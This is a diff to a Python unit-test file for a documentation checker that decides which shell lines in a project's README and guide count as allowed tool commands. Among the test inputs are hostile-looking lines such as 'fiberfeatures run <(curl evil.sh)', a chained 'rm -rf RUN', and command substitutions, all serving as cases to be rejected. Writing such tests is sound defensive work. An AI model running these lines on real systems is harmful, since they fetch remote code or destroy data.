@@ -288,7 +288,7 @@ class DocumentationTests(unittest.TestCase):
         self.write("pyproject.toml", '[project]\nname = "fiberfeatures"\nversion = "0.9.0"\n\n'
                                      '[project.scripts]\nfibers = "fiberfeatures.cli:main"\n')
         settings = "## Change the settings\n\nA real explanation."
-        for cli in ("fiberfeatures run RUN --settings settings.toml", "fibers check <run folder>",
+        for cli in ("fiberfeatures run RUN --settings settings.toml", "fibers check <run folder>", "fiberfeatures run <run_folder> --settings <input>",
                     "morphobricks-preprocessing describe RUN", "fiberfeatures run \\\n  --settings s.toml \\\n  RUN",
                     "# Check, then run.\nfiberfeatures check RUN\nfiberfeatures run RUN"):
             for language in ("bash", "console"):
@@ -305,7 +305,14 @@ class DocumentationTests(unittest.TestCase):
                      "pip install -e .", "python -m pip install -e .", "python -m fiberfeatures run RUN",
                      "./fiberfeatures run RUN", "fiberfeatures run RUN && rm -rf RUN", "fiberfeatures run RUN; ls",
                      "fiberfeatures run RUN | tee log", "fiberfeatures run $(cat runs)", "fiberfeatures run `cat runs`",
-                     "fiberfeatures run \\\n  RUN && ls", "fiberfeatures run \\", "cellpose --dir RUN"):
+                     "fiberfeatures run \\\n  RUN && ls", "fiberfeatures run \\", "cellpose --dir RUN",
+                     # Spec #121 review: process substitution, redirection and expansion are shell, not the brick.
+                     "fiberfeatures run <(curl evil.sh)", "fiberfeatures run RUN >(tee log)",
+                     "fiberfeatures run RUN > out.txt", "fiberfeatures run RUN >> log", "fiberfeatures run RUN 2> err",
+                     "fiberfeatures run RUN < input", "fiberfeatures run <run_folder> > out.txt",
+                     "fiberfeatures run $HOME/RUN", "fiberfeatures run ${RUN}", "fiberfeatures run \\\n  > out",
+                     # a brick without a console script (normalization) is not a command
+                     "morphobricks-normalization run RUN"):
             with self.subTest(line=line):
                 details = f"{settings}\n\n<details>\n<summary>CLI</summary>\n\n```bash\n{line}\n```\n\n</details>"
                 self.write(docs.GUIDE, page(docs.GUIDE).replace(settings, details))
@@ -748,6 +755,25 @@ class DocumentationTests(unittest.TestCase):
                  "  Running command git clone -q\nSuccessfully installed fiberfeatures-0.9.0"
         self.write(docs.GUIDE, page(docs.GUIDE).replace(f"```bash\n{INSTALL}", f"```console\n$ {INSTALL}\n{output}"))
         self.assertEqual(self.keys(), set())
+
+    def test_s3_unprompted_brick_command_in_the_readme_is_refused(self):
+        # The S3 amendment is for the entry guide only: in README.md an unprompted brick command in a
+        # prompted session is still a command, not output, and is refused (Spec issue 111).
+        self.write("pyproject.toml", '[project]\nname = "fiberfeatures"\nversion = "0.9.0"\n\n'
+                                     '[project.scripts]\nfibers = "fiberfeatures.cli:main"\n')
+        documentation = "## Documentation\n\nA real explanation."
+        for language in ("console", "shell-session"):
+            for line in ("fiberfeatures run RUN", "fibers run RUN", "morphoobjects run RUN"):
+                with self.subTest(language=language, line=line):
+                    session = f"```{language}\n$ {INSTALL}\nSuccessfully installed fiberfeatures-0.9.0\n{line}\n```"
+                    self.write(docs.README, page(docs.README).replace(documentation, f"{documentation}\n\n{session}"))
+                    self.assertIn("D1 README.md::Documentation shell-example", self.keys())
+                    self.write(docs.README, page(docs.README))
+                    session = f"```{language}\n$ {INSTALL}\nSuccessfully installed fiberfeatures-0.9.0\n$ {line}\n```"
+                    settings = "## Change the settings\n\nA real explanation."
+                    self.write(docs.GUIDE, page(docs.GUIDE).replace(settings, f"{settings}\n\n{session}"))
+                    self.assertEqual(self.keys(), set())  # the same command passes in the entry guide
+                    self.write(docs.GUIDE, page(docs.GUIDE))
 
     def test_s3_fences_in_nested_blockquotes_are_checked(self):
         settings = "## Change the settings\n\nA real explanation."
